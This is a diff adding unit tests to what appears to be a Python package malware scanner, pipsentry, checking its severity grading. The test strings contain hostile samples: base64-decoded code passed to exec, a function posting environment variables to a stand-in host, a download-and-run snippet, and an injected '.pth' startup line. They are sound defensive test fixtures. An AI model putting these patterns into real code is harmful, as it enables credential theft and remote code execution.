@@ -684,3 +684,65 @@ def test_the_note_about_omitted_findings_is_as_serious_as_they_are(tmp_path):
     found = analyze_tar(path)
     assert any("5 more similar" in f.reason for f in found)
     assert score_findings([asdict(f) for f in found])["severity"] == "low"
+
+
+def test_a_gap_in_fixed_code_is_not_a_whole_payload():
+    fixed = "import base64\nn = base64.b64decode(a.b).decode()\nexec(f'def f(x):\\n    return x.{n}\\n')"
+    assert level(one("import a\n" + fixed)) == "medium"
+    whole = "import a, base64\nn = base64.b64decode(a.b).decode()\nexec(f'import os\\n{n}\\n')"
+    assert level(one(whole)) == "high"
+    assert level(one("import a, base64\nexec(base64.b64decode(a.b))")) == "high"
+
+
+def test_text_put_together_at_run_time_is_generated_not_decoded():
+    code = "import a\ndef f(x):\n    exec(''.join(reversed([a.b, 'c', 'd'])))\n"
+    assert "decoded_execution" not in {f.check for f in flow(one(code))}
+
+
+def test_a_few_variables_chosen_by_prefix_are_like_one_secret():
+    code = (
+        "import os, requests\ndef f():\n"
+        "    d = {k: v for k, v in os.environ.items() if k.startswith('DEMO_')}\n"
+        "    requests.post('https://x.invalid', json=d)\n"
+    )
+    assert level(one(code)) == "low"
+    assert level(one(code + "f()\n")) == "high"
+    assert level(one(code.replace("k.startswith('DEMO_')", "k"))) == "high"
+    both = "(k.startswith('DEMO_') or k.startswith('DEMOS_')) and k != 'x'"
+    assert level(one(code.replace("k.startswith('DEMO_')", both))) == "low"
+    either = "k.startswith('DEMO_') or k"
+    assert level(one(code.replace("k.startswith('DEMO_')", either))) == "high"
+
+
+def test_none_is_not_the_name_of_a_file():
+    code = (
+        "import requests, subprocess\nP = None\n"
+        "open(P, 'wb').write(requests.get(U).content)\nsubprocess.run([P, 'x'])\n"
+    )
+    assert "dropped_execution" not in {f.check for f in flow(one(code))}
+
+
+def test_namespace_startup_line_of_current_setuptools():
+    from pipsentry.static_analysis.patterns import GENERATED_PTH
+
+    line = (
+        "import sys, types, os;p = os.path.join(sys._getframe(1).f_locals['sitedir'], "
+        "*('google', 'cloud'));importlib = __import__('importlib.util');"
+        "__import__('importlib.machinery');m = sys.modules.setdefault('google.cloud', "
+        "importlib.util.module_from_spec(importlib.machinery.PathFinder.find_spec("
+        "'google.cloud', [os.path.dirname(p)])));m = m or sys.modules.setdefault("
+        "'google.cloud', types.ModuleType('google.cloud'));mp = (m or []) and "
+        "m.__dict__.setdefault('__path__',[]);(p not in mp) and mp.append(p);"
+        "m and setattr(sys.modules['google'], 'cloud', m)"
+    )
+    assert GENERATED_PTH.fullmatch(line)
+    assert not GENERATED_PTH.fullmatch(line + ";import evil")
+    assert not GENERATED_PTH.fullmatch(line.replace("'google'", "evil()"))
+
+
+def test_example_webhooks_in_manuals_are_not_collectors():
+    from pipsentry.static_analysis.patterns import catches_data
+
+    host = "https://hooks.slack.com/services/"
+    assert not catches_data(host + "T00000000/B00000000/XXXXXXXXXXXXXXXXXXXXXXXX")
+    assert catches_data(host + "T01ABCDEF/B01ABCDEF/a8Zk2LmN4pQ6rS8tU0vW2xY4")
